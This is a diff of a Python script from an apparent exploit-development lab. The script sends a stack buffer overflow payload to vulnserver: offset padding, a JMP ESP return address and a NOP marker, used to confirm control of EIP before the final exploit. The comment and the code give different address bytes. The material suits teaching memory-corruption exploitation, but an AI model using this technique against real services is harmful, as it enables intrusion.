@@ -1,16 +1,32 @@
-#!/usr/bin/python3
+#!/usr/bin/env python3
 import socket
 
-TARGET_IP   = '10.10.4.64'  # Your vulnserver IP
-TARGET_PORT = 9999          # Your vulnserver Port
+TARGET_IP   = "10.10.4.64"  # CHANGE
+TARGET_PORT = 9999
 
-# UPDATE THIS after finding JMP ESP address
-JMP_ESP = b"\x90\xFB\x14\x10"   # Example: 0x1002A013 → \x13\xA0\x02\x10
-                                # Example: 0x0114FB90 → \x90\xFB\x14\x10
-payload = b"A" * 152 + JMP_ESP  # 152 padding + JMP ESP
+OFFSET_EIP  = 152          # CHANGE
+# Example from your lab; MUST be updated using vulnserver / mona output on each machine
+#  0x745C14A7 = \xA7\x14\x5C\x74
+JMP_ESP     = b"\xCC\x14\x5C\x74"  # CHANGE: little‑endian address of JMP ESP in myvuln.dll
 
-s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-s.connect((TARGET_IP, TARGET_PORT))
-s.send(payload)
-s.close()
-print("JMP ESP sent - ESP points to buffer!")
+def main():
+    padding = b"A" * OFFSET_EIP
+    eip     = JMP_ESP
+    # Simple marker so we can see ESP is pointing into this region
+    marker  = b"\x90" * 16 + b"BBBBCCCCDDDD"
+
+    payload = padding + eip + marker
+
+    print(f"[*] Sending {len(payload)} bytes to test JMP ESP...")
+    s = socket.socket()
+    s.connect((TARGET_IP, TARGET_PORT))
+    s.sendall(payload)
+    s.close()
+
+    print("[*] In the crash:")
+    print("  - EIP should equal your JMP ESP address.")
+    print("  - ESP should point into the NOP/marker region.")
+    print("If that looks correct, JMP_ESP is ready for the final exploit.")
+
+if __name__ == "__main__":
+    main()
